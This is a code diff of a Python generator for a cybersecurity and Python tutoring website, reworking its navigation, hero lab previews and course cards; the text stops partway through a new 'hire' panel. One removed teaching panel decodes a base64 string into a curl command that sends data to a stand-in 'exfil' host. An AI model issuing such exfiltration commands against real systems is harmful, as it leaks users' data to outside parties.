@@ -33,8 +33,40 @@ def _nav_current(slug: str, target: str) -> str:
     return ' aria-current="page"' if slug == target else ""
 
 
+_ICONS: dict[str, str] = {
+    "sun": '<circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M6.34 17.66l-1.41 1.41M19.07 4.93l-1.41 1.41"/>',
+    "moon": '<path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/>',
+    "shield": '<path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>',
+    "terminal": '<polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/>',
+    "server": '<rect x="2" y="2" width="20" height="8" rx="2" ry="2"/><rect x="2" y="14" width="20" height="8" rx="2" ry="2"/><line x1="6" y1="6" x2="6.01" y2="6"/><line x1="6" y1="18" x2="6.01" y2="18"/>',
+    "award": '<circle cx="12" cy="8" r="6"/><path d="M15.477 12.89 17 22l-5-3-5 3 1.523-9.11"/>',
+    "crown": '<path d="M2 17l3-10 5 5 2-7 2 7 5-5 3 10H2z"/><path d="M4 21h16"/>',
+    "code": '<polyline points="16 18 22 12 16 6"/><polyline points="8 6 2 12 8 18"/>',
+    "layers": '<polygon points="12 2 2 7 12 12 22 7 12 2"/><polyline points="2 17 12 22 22 17"/><polyline points="2 12 12 17 22 12"/>',
+    "workflow": '<rect x="3" y="3" width="6" height="6" rx="1"/><rect x="15" y="15" width="6" height="6" rx="1"/><path d="M9 6h6v9"/>',
+    "cloud": '<path d="M17.5 19H9a7 7 0 1 1 6.71-9h1.79a4.5 4.5 0 1 1 0 9Z"/>',
+    "book": '<path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20"/><path d="M6.5 2H20v20H6.5A2.5 2.5 0 0 1 4 19.5v-15A2.5 2.5 0 0 1 6.5 2z"/>',
+    "compass": '<circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/>',
+    "file": '<path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><polyline points="14 2 14 8 20 8"/>',
+    "chevron-down": '<polyline points="6 9 12 15 18 9"/>',
+}
+
+
+def _icon(name: str, size: int = 20, cls: str = "") -> str:
+    extra = f" {cls}" if cls else ""
+    return (
+        f'<svg class="icon{extra}" width="{size}" height="{size}" viewBox="0 0 24 24" '
+        f'fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" '
+        f'stroke-linejoin="round" aria-hidden="true">{_ICONS[name]}</svg>'
+    )
+
+
 def _render_header(slug: str) -> str:
-    courses_active = slug in {"courses.html", "cybersecurity.html", "python.html", "isc2-cc.html", "chess-and-strategy.html"}
+    courses_active = slug in {
+        "courses.html", "cybersecurity.html", "python.html",
+        "isc2-cc.html", "chess-and-strategy.html", "track-selector.html",
+    }
+    trigger_cls = "nav-dropdown-trigger is-current" if courses_active else "nav-dropdown-trigger"
     return f"""  <a href="#main-content" class="skip-link">Skip to main content</a>
 
   <header class="nav-shell">
@@ -54,8 +86,8 @@ def _render_header(slug: str) -> str:
         <a href="index.html"{_nav_current(slug, "index.html")}>Home</a>
 
         <div class="nav-dropdown">
-          <button type="button" class="nav-dropdown-trigger" aria-expanded="false" aria-controls="courses-dropdown">
-            1-to-1 Courses <span aria-hidden="true">&#9662;</span>
+          <button type="button" class="{trigger_cls}" aria-expanded="false" aria-controls="courses-dropdown">
+            Learn {_icon("chevron-down", 16)}
           </button>
           <ul id="courses-dropdown" class="nav-dropdown-menu" hidden>
             <li><a href="courses.html"{_nav_current(slug, "courses.html")}>All 1-to-1 Courses</a></li>
@@ -63,15 +95,20 @@ def _render_header(slug: str) -> str:
             <li><a href="python.html"{_nav_current(slug, "python.html")}>Python, Data &amp; Backend (28+ Labs)</a></li>
             <li><a href="isc2-cc.html"{_nav_current(slug, "isc2-cc.html")}>ISC2 CC Exam Prep (23 Labs)</a></li>
             <li><a href="chess-and-strategy.html"{_nav_current(slug, "chess-and-strategy.html")}>Chess, Board Games &amp; Kids</a></li>
+            <li><a href="track-selector.html"{_nav_current(slug, "track-selector.html")}>Cyber Track Matcher</a></li>
           </ul>
         </div>
 
-        <a href="track-selector.html"{_nav_current(slug, "track-selector.html")}>Track Matcher</a>
         <a href="software.html"{_nav_current(slug, "software.html")}>Software Studio</a>
         <a href="about.html"{_nav_current(slug, "about.html")}>About</a>
         <a href="contact.html"{_nav_current(slug, "contact.html")}>Contact</a>
-        <a class="pill pill-primary" href="contact.html">Book 45-Min Trial</a>
-        <button type="button" id="theme-toggle" class="btn btn-ghost" aria-label="Toggle Dark Mode">🌙</button>
+
+        <div class="nav-actions">
+          <a class="btn btn-primary btn-sm" href="contact.html">Book a Call</a>
+          <button type="button" id="theme-toggle" class="theme-btn" aria-label="Switch to dark mode" aria-pressed="false">
+            {_icon("moon", 18, "icon-moon")}{_icon("sun", 18, "icon-sun")}
+          </button>
+        </div>
       </nav>
     </div>
   </header>"""
@@ -84,24 +121,25 @@ FOOTER_HTML = """  <footer class="footer">
         <p class="small">Global 1-to-1 lab-first technical coaching &amp; dependable custom software engineering.</p>
       </div>
 
-      <div class="footer-links" aria-label="Programs">
+      <div class="footer-links" aria-label="Learn With Me">
+        <a href="courses.html">All 1-to-1 Courses</a>
         <a href="cybersecurity.html">Cybersecurity Academy</a>
         <a href="python.html">Python, Data &amp; Backend</a>
         <a href="isc2-cc.html">ISC2 CC Exam Prep</a>
-        <a href="track-selector.html">Career Track Matcher</a>
         <a href="chess-and-strategy.html">Chess &amp; Strategy</a>
+        <a href="track-selector.html">Cyber Track Matcher</a>
       </div>
 
-      <div class="footer-links" aria-label="Studio &amp; Downloads">
-        <a href="courses.html">All 1-to-1 Courses</a>
-        <a href="software.html">Software Studio</a>
+      <div class="footer-links" aria-label="Hire &amp; Resources">
+        <a href="software.html">Software Studio (Hire Me)</a>
+        <a href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Python Tuition PDF</a>
         <a href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Cybersecurity PDF</a>
-        <a href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Python Programme PDF</a>
-        <a href="contact.html">Book Trial / Contact</a>
+        <a href="about.html">About Adewale</a>
+        <a href="contact.html">Book a Call / Contact</a>
       </div>
     </div>
 
-    <p class="small copyright">&copy; 2026 Logicbase Software &amp; Educational Services &middot; Worldwide 1-to-1 Delivery via Webcam</p>
+    <p class="small copyright">&copy; 2026 Logicbase Software &amp; Educational Services &middot; Worldwide 1-to-1 Coaching &amp; Remote Engineering</p>
   </footer>"""
 
 
@@ -194,36 +232,27 @@ def page_index() -> str:
             "url": f"{BASE_URL}/",
         },
     ]
-    body = """    <section id="hero" class="hero section">
+    body = f"""    <section id="hero" class="hero">
       <div class="container hero-grid">
         <div class="hero-copy reveal">
-          <p class="eyebrow">Global 1-to-1 Lab-First Academy + Software Studio</p>
-          <h1>Master cybersecurity &amp; Python through live labs. Ship dependable software.</h1>
-          <p class="lede">Two core crafts built to one standard: <strong>strictly 1-to-1, hands-on technical coaching</strong> (zero group cohorts, zero dry slide marathons) and <strong>production-grade software engineering</strong>. Drive real investigations and live code in Kali Linux, Wireshark, Packet Tracer, Python, Pandas &amp; SQL over screen share from anywhere in the world.</p>
+          <p class="eyebrow">1-to-1 Technical Academy &amp; Software Studio</p>
+          <h1>Master real-world tech. Ship dependable software.</h1>
+          <p class="lede">Two disciplines built to one standard: <strong>strictly 1-to-1 live coaching</strong> across Cybersecurity, Python &amp; Strategy—and <strong>security-first software engineering</strong> for teams and founders worldwide.</p>
 
           <div class="cta">
-            <a class="btn btn-primary" href="courses.html">Explore 1-to-1 Courses</a>
-            <a class="btn btn-accent" href="python.html">Python &amp; Data Academy</a>
-            <a class="btn btn-orange" href="contact.html">Book 45-Min Trial</a>
-          </div>
-
-          <div class="hero-meta">
-            <span>Zero Group Cohorts</span>
-            <span class="badge-orange">100% Free Local Labs</span>
-            <span>Cybersecurity &amp; Python</span>
-            <span class="badge-orange">GitHub Portfolios From Day 1</span>
+            <a class="btn btn-primary" href="#audience-showcase" data-activate-tab="aud-tab-learn">Explore 1-to-1 Learning</a>
+            <a class="btn btn-secondary" href="software.html">Hire Software Studio</a>
           </div>
         </div>
 
         <div class="hero-visual reveal">
-          <div class="lab-peek" id="lab-peek" aria-label="Interactive sample lab preview">
+          <div class="lab-peek" id="lab-peek" aria-label="Live academy and engineering preview">
             <div class="lab-peek-head">
-              <span class="lab-peek-title">Live Trial Preview &middot; Click a Clue</span>
-              <div class="lab-peek-tabs" role="tablist" aria-label="Sample live lab previews">
-                <button type="button" class="lab-tab-btn" role="tab" id="lab-t1" aria-selected="true" aria-controls="lab-p1">1. Magic Bytes</button>
-                <button type="button" class="lab-tab-btn" role="tab" id="lab-t2" aria-selected="false" aria-controls="lab-p2">2. Base64 Script</button>
-                <button type="button" class="lab-tab-btn" role="tab" id="lab-t3" aria-selected="false" aria-controls="lab-p3">3. Auth Triage</button>
-                <button type="button" class="lab-tab-btn" role="tab" id="lab-t4" aria-selected="false" aria-controls="lab-p4">4. Python Audit</button>
+              <span class="lab-peek-title">Live Proof Preview &middot; Switch Discipline</span>
+              <div class="lab-peek-tabs" role="tablist" aria-label="Sample live previews">
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t1" aria-selected="true" aria-controls="lab-p1">1. Cyber Lab</button>
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t2" aria-selected="false" aria-controls="lab-p2">2. Python Audit</button>
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t3" aria-selected="false" aria-controls="lab-p3">3. System Spec</button>
               </div>
             </div>
 
@@ -231,38 +260,33 @@ def page_index() -> str:
               <pre>$ head -c 8 Q4_Invoice_Urgent.pdf | xxd
 00000000: 4d5a 9000 0300 0000   MZ......  &lt;-- Windows .exe!
 # Expected real PDF header: 2550 4446 (%PDF)</pre>
-              <p><strong>Day 0 cyber skill:</strong> Learners spot disguised malware by inspecting raw hex headers rather than trusting filenames.</p>
+              <p><strong>Zero-install cyber lab:</strong> Learners catch disguised malware by inspecting raw hex headers rather than trusting filenames.</p>
             </div>
 
             <div class="lab-peek-panel" role="tabpanel" id="lab-p2" aria-labelledby="lab-t2" hidden>
-              <pre>$ echo "Y3VybCBodHRwczovL3BheS16dW1hLXNlY3VyZS5leGFtcGxlL2V4ZmlsP3VzZXI9YWRtaW4=" | base64 -d
-curl https://pay-zuma-secure.example/exfil?user=admin</pre>
-              <p><strong>Encoding vs Encryption:</strong> Students decode live payloads themselves to understand why Base64 offers zero secrecy.</p>
-            </div>
-
-            <div class="lab-peek-panel" role="tabpanel" id="lab-p3" aria-labelledby="lab-t3" hidden>
-              <pre>03:11:04 UTC  FAILED   t.okafor   185.220.101.47  (x6 bursts)
-03:14:09 UTC  SUCCESS  t.okafor   185.220.101.47  &lt;-- Compromised!</pre>
-              <p><strong>Cyber trial preview:</strong> Solve this exact 3-clue zero-install mini breach yourself during your 45-minute cybersecurity trial call.</p>
-            </div>
-
-            <div class="lab-peek-panel" role="tabpanel" id="lab-p4" aria-labelledby="lab-t4" hidden>
               <pre>dups = df[df.duplicated("order_id")]       # ZM-104: ₦48,000 leaked!
 expired = df[df["sale_date"] &gt; "2025-01-15"]  # ZM-111: ₦14,000 promo
 # Total ZumaMart trial leaks caught live in Python: ₦84,500</pre>
-              <p><strong>Python trial preview:</strong> Run <em>Operation Revenue Leak</em> live in your browser (<a class="link" style="color:#ffd166;" href="contact.html?topic=python">book free 45-min Python trial &rarr;</a>).</p>
+              <p><strong>Python trial preview:</strong> Solve <em>Operation Revenue Leak</em> live in your browser during a free 45-minute trial call.</p>
             </div>
 
-            <div style="margin-top: 14px; display:flex; gap:10px; flex-wrap:wrap; align-items:center; justify-content:space-between;">
-              <a class="link" style="color:#7dd3fc;" href="track-selector.html">Cyber Track Matcher (2 mins) &rarr;</a>
-              <a class="link" style="color:#ffd166;" href="python.html">Inspect 28-Session Python Track &rarr;</a>
+            <div class="lab-peek-panel" role="tabpanel" id="lab-p3" aria-labelledby="lab-t3" hidden>
+              <pre>Stack:  FastAPI / Django / Node.js + SQL &amp; NoSQL
+Auth:   Argon2 + JWT rotation + strict RBAC checks
+Ship:   Docker Compose + CI tests + documented handover</pre>
+              <p><strong>Software Studio:</strong> Dependable APIs, cloud systems, and offline/online EdTech platforms built with security by default.</p>
+            </div>
+
+            <div class="lab-peek-foot">
+              <a href="track-selector.html">Cyber Track Matcher &rarr;</a>
+              <a href="contact.html">Book a 45-Min Call &rarr;</a>
             </div>
           </div>
         </div>
       </div>
     </section>
 
-    <section class="metrics-bar" aria-label="Academy highlights">
+    <section class="metrics-bar" aria-label="Logicbase highlights">
       <div class="container metrics-grid">
         <div class="metric-item"><strong>142+</strong><span>Custom Lab Sessions</span></div>
         <div class="metric-item"><strong>28 Labs</strong><span>Python &amp; Data Flagship</span></div>
@@ -272,164 +296,261 @@ expired = df[df["sale_date"] &gt; "2025-01-15"]  # ZM-111: ₦14,000 promo
       </div>
     </section>
 
-    <section class="section alt">
+    <section id="audience-showcase" class="section alt">
       <div class="container">
         <div class="section-header reveal">
-          <p class="eyebrow">Explore Logicbase</p>
-          <h2>Six specialised pillars under one roof.</h2>
-          <p class="lede">Every offering has its own dedicated roadmap, live lab philosophy, and transparent path to start.</p>
+          <p class="eyebrow">Choose Your Path</p>
+          <h2>Built for both learners and hiring teams.</h2>
+          <p class="lede">Switch below to inspect your exact path—without wading through details meant for someone else.</p>
         </div>
 
-        <div class="track-grid">
-          <div class="track-card reveal">
-            <span class="status-badge available">Flagship &middot; 1-to-1</span>
-            <h3>Cybersecurity, Networking &amp; Linux</h3>
-            <p>Go from zero technical experience (or uni IT basics) to practitioner capability across DFIR, SOC, Network Security, Pentesting, AppSec, Cloud, or GRC.</p>
-            <ul class="feature-benefits">
-              <li>100% free local labs (Kali, Wireshark, Packet Tracer)</li>
-              <li>Branded offline PDF handouts &amp; quizzes every class</li>
-              <li>72–81 session career roadmaps + capstones</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="cybersecurity.html">View full curriculum &amp; labs &rarr;</a></p>
-          </div>
-
-          <div class="track-card reveal">
-            <span class="status-badge available">Flagship &middot; 28 Labs</span>
-            <h3>Python for Data Analysis &amp; Automation</h3>
-            <p>Code-first 1-to-1 training from total beginner to automated business reporting, cleaning real messy CSVs, querying SQL databases, and visual storyboards.</p>
-            <ul class="feature-benefits">
-              <li>Python 3.12+, Pandas, NumPy, SQLite SQL &amp; Matplotlib</li>
-              <li>GitHub portfolio commits + PEP 257 docstrings from Session 1</li>
-              <li>28-session Flagship or 16-session Fast-Track + Capstone</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="python.html">Explore 28-session Python track &rarr;</a></p>
-          </div>
-
-          <div class="track-card reveal">
-            <span class="status-badge available">Active &middot; Live Coding</span>
-            <h3>1-to-1 Backend Engineering &amp; APIs</h3>
-            <p>Practical live coaching for building real REST APIs, database models, authentication, and full-stack integrations—never stuck in tutorial loops.</p>
-            <ul class="feature-benefits">
-              <li>Django, FastAPI, or Node.js (NestJS) backends</li>
-              <li>SQL &amp; NoSQL: PostgreSQL, SQLite, MySQL &amp; MongoDB</li>
-              <li>Git branches, auth security &amp; traceback debugging</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="python.html#backend">Explore 1-to-1 backend coaching &rarr;</a></p>
-          </div>
-
-          <div class="track-card reveal">
-            <span class="status-badge available">Certification &middot; 23 Labs</span>
-            <h3>ISC2 CC Exam Prep Path</h3>
-            <p>A dedicated 23-session cherry-picked path aligned 100% to all five official ISC2 CC exam domains through live hands-on labs instead of cramming.</p>
-            <ul class="feature-benefits">
-              <li>Covers all 5 official exam weights cleanly</li>
-              <li>Optional +7 session Networking pre-sprint</li>
-              <li>Full credit into any career track later</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="isc2-cc.html">Explore 23-session syllabus &rarr;</a></p>
-          </div>
-
-          <div class="track-card reveal">
-            <span class="status-badge available">Active Since 2015 &middot; 1-to-1</span>
-            <h3>Chess, Board Games &amp; Young Learners</h3>
-            <p>Private coaching in Chess Mastery, Scrabble strategy, logical reasoning, digital literacy, and beginner coding for ages 6+ and adult thinkers.</p>
-            <ul class="feature-benefits">
-              <li>Tactics, endgames &amp; tournament readiness</li>
-              <li>Visible progress updates shared with parents</li>
-              <li>Builds analytical discipline for STEM &amp; cyber</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="chess-and-strategy.html">Explore Chess &amp; Kids 1-to-1 &rarr;</a></p>
-          </div>
-
-          <div class="track-card reveal">
-            <span class="status-badge available">Engineering Studio &middot; B2B</span>
-            <h3>Software, APIs &amp; Cloud Builds</h3>
-            <p>Custom web applications, backend APIs, secure cloud deployments, and offline/online assessment platforms engineered with clean architecture.</p>
-            <ul class="feature-benefits">
-              <li>API-first architecture &amp; SQL/NoSQL data layers</li>
-              <li>Threat modelling &amp; secure CI/CD baked in</li>
-              <li>Custom EdTech &amp; interactive lab tooling</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="software.html">Explore Software Studio &rarr;</a></p>
+        <div class="audience-bar reveal">
+          <div class="audience-tabs" role="tablist" aria-label="Choose your path">
+            <button type="button" class="audience-tab" role="tab" id="aud-tab-learn" aria-selected="true" aria-controls="aud-panel-learn">Learn With Me — 1-to-1 Coaching</button>
+            <button type="button" class="audience-tab" role="tab" id="aud-tab-hire" aria-selected="false" aria-controls="aud-panel-hire">Hire Me — Software Studio</button>
           </div>
         </div>
 
-        <div class="education-cta reveal">
-          <h4>Python for Data Analysis &amp; Automation — Now Live!</h4>
-          <p>Our <strong>28-session 1-to-1 Python, Pandas &amp; SQL</strong> track and free 45-minute <em>Operation Revenue Leak</em> trial are ready today, alongside custom 1-to-1 Backend coaching—with <strong>Phase 2 Structured Backend SWE</strong> and <strong>JavaScript &amp; Modern Web</strong> next.</p>
-          <div class="cta" style="justify-content:center;">
-            <a class="btn btn-primary" href="python.html">Explore Python Academy</a>
-            <a class="btn btn-ghost" href="courses.html">Browse Full Course Catalogue</a>
+        <div id="aud-panel-learn" class="audience-panel" role="tabpanel" aria-labelledby="aud-tab-learn">
+          <div class="track-grid">
+            <article class="track-card">
+              <span class="icon-badge">{_icon("shield")}</span>
+              <span class="status-badge available">Flagship &middot; 114 Labs</span>
+              <h3>Cybersecurity, Networking &amp; Linux</h3>
+              <p>Go from zero technical background to practitioner capability across DFIR, SOC, Network Security, Pentesting, AppSec, Cloud, or GRC.</p>
+              <ul class="feature-benefits">
+                <li>100% free local labs (Kali, Wireshark, Packet Tracer)</li>
+                <li>72–81 session career tracks + capstone portfolio</li>
+              </ul>
+              <div class="card-foot"><a class="link" href="cybersecurity.html">View curriculum &amp; labs &rarr;</a></div>
+            </article>
+
+            <article class="track-card">
+              <span class="icon-badge">{_icon("terminal")}</span>
+              <span class="status-badge available">Flagship &middot; 28 Labs</span>
+              <h3>Python for Data Analysis &amp; Automation</h3>
+              <p>Code-first 1-to-1 training from scratch to cleaning messy datasets, querying SQL databases, charts, and automated Excel/API pipelines.</p>
+              <ul class="feature-benefits">
+                <li>Pandas, NumPy, SQLite SQL, Matplotlib &amp; Seaborn</li>
+                <li>GitHub commits &amp; PEP 257 docstrings from Session 1</li>
+              </ul>
+              <div class="card-foot"><a class="link" href="python.html">Explore 28-session track &rarr;</a></div>
+            </article>
+
+            <article class="track-card">
+              <span class="icon-badge">{_icon("server")}</span>
+              <span class="status-badge available">Active &middot; Live Coding</span>
+              <h3>1-to-1 Backend Engineering &amp; APIs</h3>
+              <p>Build real REST APIs, database schemas, authentication, and frontend integrations live on screen share—no tutorial loops.</p>
+              <ul class="feature-benefits">
+                <li>Django, FastAPI, or Node.js (NestJS) backends</li>
+                <li>SQL &amp; NoSQL: PostgreSQL, SQLite, MySQL, MongoDB</li>
+              </ul>
+              <div class="card-foot"><a class="link" href="python.html#backend">Explore backend coaching &rarr;</a></div>
+            </article>
+
+            <article class="track-card">
+              <span class="icon-badge">{_icon("award")}</span>
+              <span class="status-badge available">Certification &middot; 23 Labs</span>
+              <h3>ISC2 CC Exam Prep Path</h3>
+              <p>A cherry-picked 23-session path covering 100% of all five official ISC2 CC exam domains through live labs instead of rote cramming.</p>
+              <ul class="feature-benefits">
+                <li>Optional +7 session Networking pre-sprint</li>
+                <li>Full credit into any career track later</li>
+              </ul>
+              <div class="card-foot"><a class="link" href="isc2-cc.html">Inspect 23-session syllabus &rarr;</a></div>
+            </article>
+
+            <article class="track-card">
+              <span class="icon-badge warm">{_icon("crown")}</span>
+              <span class="status-badge available">Since 2015 &middot; Ages 6+</span>
+              <h3>Chess, Board Games &amp; Kids</h3>
+              <p>Private coaching in Chess Mastery, Scrabble strategy, logical reasoning, digital literacy, and beginner coding for kids and adults.</p>
+              <ul class="feature-benefits">
+                <li>Tactics, endgames &amp; tournament readiness</li>
+                <li>Visible progress updates shared with parents</li>
+              </ul>
+              <div class="card-foot"><a class="link" href="chess-and-strategy.html">Explore strategy coaching &rarr;</a></div>
+            </article>
+
+            <article class="track-card">
+              <span class="icon-badge warm">{_icon("compass")}</span>
+              <span class="status-badge coming-soon">Guided Entry &middot; Free Trial</span>
+              <h3>Not Sure Where to Start?</h3>
+              <p>Match your ideal Cybersecurity specialisation in 2 minutes, browse all 8 offerings (including upcoming JavaScript), or book a live trial.</p>
+              <ul class="feature-benefits">
+                <li>Interactive 12-question Cyber Track Matcher</li>
+                <li>Free 45-minute zero-install trial session</li>
+              </ul>
+              <div class="card-foot" style="display:flex; gap:14px; flex-wrap:wrap;">
+                <a class="link" href="track-selector.html">Track Matcher &rarr;</a>
+                <a class="link" href="courses.html">All Courses &rarr;</a>
+              </div>
+            </article>
+          </div>
+
+          <div class="subblock">
+            <h3 class="subblock-title">How every 90-minute 1-to-1 session works</h3>
+            <p class="small">Zero crowded cohorts and zero paywalled sandboxes—one repeatable coaching rhythm every call.</p>
+            <div class="rhythm-strip">
+              <div class="rhythm-step">
+                <strong>1. Clear Mental Model</strong>
+                <span>Plain-English analogies and crisp visuals before acronyms or syntax appear.</span>
+              </div>
+              <div class="rhythm-step">
+                <strong>2. Live Code / Lab Demo</strong>
+                <span>Watch real scripts, messy CSVs, SQL queries, or packet captures run and debugged live.</span>
+              </div>
+              <div class="rhythm-step">
+                <strong>3. You Drive Live</strong>
+                <span>Share your screen and build every step yourself with calm real-time coaching.</span>
+              </div>
+              <div class="rhythm-step">
+                <strong>4. GitHub &amp; Offline Practice</strong>
+                <span>Leave with PDF cheat sheets, offline checkers, and practice labs reviewed next call.</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="subblock">
+            <h3 class="subblock-title">Free public guides &amp; syllabi</h3>
+            <p class="small">Inspect exact session counts, tools, and transparent tuition before booking.</p>
+            <div class="downloads-grid grid-2x2">
+              <a class="download-card" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">
+                <span class="dl-tag">Free PDF &middot; ₦12k/hr</span>
+                <strong>Python Programme &amp; Tuition Guide</strong>
+                <span class="small">Core, Data Analysis &amp; Backend roadmaps with exact per-track totals and pack savings.</span>
+                <span class="link">Open PDF &rarr;</span>
+              </a>
+              <a class="download-card" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">
+                <span class="dl-tag">Free PDF &middot; 3 Pages</span>
+                <strong>Cybersecurity Programme &amp; Pricing Guide</strong>
+                <span class="small">Full 5-tier cyber pathway, flexible entry bundles, monthly pacing &amp; track matrix.</span>
+                <span class="link">Open PDF &rarr;</span>
+              </a>
+              <a class="download-card" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">
+                <span class="dl-tag">Free PDF &middot; 8 Cyber Tracks</span>
+                <strong>Cybersecurity Career Tracks Overview</strong>
+                <span class="small">Compare session counts, live hours, capstones, and prerequisites across 7 branches.</span>
+                <span class="link">Open PDF &rarr;</span>
+              </a>
+              <a class="download-card" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">
+                <span class="dl-tag">Free PDF &middot; 23 Sessions</span>
+                <strong>ISC2 CC 23-Session Syllabus</strong>
+                <span class="small">100% domain-aligned lab schedule, exam format facts &amp; ISC2 Code of Ethics Canons.</span>
+                <span class="link">Open PDF &rarr;</span>
+              </a>
+            </div>
+          </div>
+
+          <div class="callout-bar">
+            <div>
+              <h3>Ready to experience a real session?</h3>
+              <p>Book a free 45-minute live trial for Cybersecurity, Python Data Analysis, or Backend—zero installs required.</p>
+            </div>
+            <a class="btn btn-primary" href="contact.html">Book Free 45-Min Trial</a>
           </div>
         </div>
-      </div>
-    </section>
 
-    <section class="section">
-      <div class="container">
-        <div class="section-header reveal">
-          <p class="eyebrow eyebrow-orange">How Learning Works Here</p>
-          <h2>No crowded groups. No paywalled sandboxes.</h2>
-          <p class="lede">Every 90-minute 1-to-1 session follows one proven four-step coaching rhythm.</p>
-        </div>
+        <div id="aud-panel-hire" class="audience-panel" role="tabpanel" aria-labelledby="aud-tab-hire" hidden>
+          <div class="grid-2">
+            <article class="track-card">
+              <span class="icon-badge">{_icon("layers")}</span>
+              <h3>Web &amp; Backend Engineering</h3>
+              <p>Maintainable backend services and responsive web applications engineered for clarity, security, and dependable uptime.</p>
+              <ul class="feature-benefits">
+                <li>API-first architecture &amp; clean contracts</li>
+                <li>SQL &amp; NoSQL data layers (PostgreSQL, MySQL, SQLite, MongoDB)</li>
+                <li>Performance profiling &amp; observability</li>
+              </ul>
+            </article>
 
-        <div class="rhythm-strip reveal">
-          <div class="rhythm-step">
-            <strong>1. See It Clearly</strong>
-            <span>Everyday analogies and clean diagrams first—we never throw raw acronyms before the concept clicks.</span>
-          </div>
-          <div class="rhythm-step">
-            <strong>2. Watch It Live</strong>
-            <span>A crisp demonstration inspecting real packet captures, Python scripts, messy CSVs, or SQL queries.</span>
-          </div>
-          <div class="rhythm-step">
-            <strong>3. Drive the Tools Live</strong>
-            <span>You share your screen and write every command yourself with calm 1-to-1 debugging and guidance.</span>
-          </div>
-          <div class="rhythm-step">
-            <strong>4. Practise Solo</strong>
-            <span>Leave with branded PDF sheets, local self-checkers, and GitHub practice tasks reviewed before your next call.</span>
-          </div>
-        </div>
+            <article class="track-card">
+              <span class="icon-badge">{_icon("workflow")}</span>
+              <h3>APIs, Automation &amp; Integrations</h3>
+              <p>Connect existing business tools cleanly with automated data pipelines, webhooks, payment flows, and internal dashboards.</p>
+              <ul class="feature-benefits">
+                <li>REST / JSON API design &amp; authentication</li>
+                <li>Third-party SaaS &amp; payment integrations</li>
+                <li>Resilient error handling &amp; clean documentation</li>
+              </ul>
+            </article>
 
-        <div class="downloads-grid reveal" style="margin-top:32px;">
-          <a class="download-card" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">
-            <span class="dl-tag">Free PDF &middot; ₦12k/hr</span>
-            <strong>Python Programme &amp; Tuition Guide</strong>
-            <span class="small">Full Core, Data Analysis &amp; Backend roadmaps with exact per-track totals &amp; pack savings.</span>
-            <span class="link">Open PDF &rarr;</span>
-          </a>
-          <a class="download-card" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">
-            <span class="dl-tag">Free PDF &middot; 3 Pages</span>
-            <strong>Cybersecurity Pricing Guide</strong>
-            <span class="small">Full 5-tier cyber pathway, flexible entry bundles, monthly pacing &amp; track matrix.</span>
-            <span class="link">Open PDF &rarr;</span>
-          </a>
-          <a class="download-card" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">
-            <span class="dl-tag">Free PDF &middot; 8 Cyber Tracks</span>
-            <strong>Cybersecurity Career Tracks Overview</strong>
-            <span class="small">Compare session counts, live hours, capstones, and prerequisites across 7 branches.</span>
-            <span class="link">Open PDF &rarr;</span>
-          </a>
-          <a class="download-card" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">
-            <span class="dl-tag">Free PDF &middot; 23 Sessions</span>
-            <strong>ISC2 CC Exam Prep Syllabus</strong>
-            <span class="small">100% domain-aligned lab schedule + exam format facts and ISC2 Code of Ethics Canons.</span>
-            <span class="link">Open PDF &rarr;</span>
-          </a>
-          <a class="download-card download-highlight" href="contact.html">
-            <span class="dl-tag">Live 45-Min Call</span>
-            <strong>Book Your Hands-On Trial</strong>
-            <span class="small">Choose Cybersecurity, Python Data Analysis, or Backend. Zero prior coding or paid tools needed.</span>
-            <span class="link">Schedule Trial &rarr;</span>
-          </a>
+            <article class="track-card">
+              <span class="icon-badge">{_icon("cloud")}</span>
+              <h3>Secure Cloud &amp; DevOps</h3>
+              <p>Harden infrastructure, CI/CD pipelines, and access controls so every deployment stays repeatable and least-privilege.</p>
+              <ul class="feature-benefits">
+                <li>IAM least-privilege &amp; secret hygiene</li>
+                <li>Containerisation (Docker) &amp; automated checks</li>
+                <li>Threat modelling &amp; baseline hardening</li>
+              </ul>
+            </article>
+
+            <article class="track-card">
+              <span class="icon-badge warm">{_icon("book")}</span>
+              <h3>Custom EdTech &amp; Lab Workbenches</h3>
+              <p>Purpose-built learning platforms, offline-capable HTML assessment engines, gradebooks, and automated curriculum tooling.</p>
+              <ul class="feature-benefits">
+                <li>Tamper-evident offline quizzes &amp; CSV gradebooks</li>
+                <li>Interactive browser sandboxes &amp; lab generators</li>
+                <li>Accessible multi-device UI design</li>
+              </ul>
+            </article>
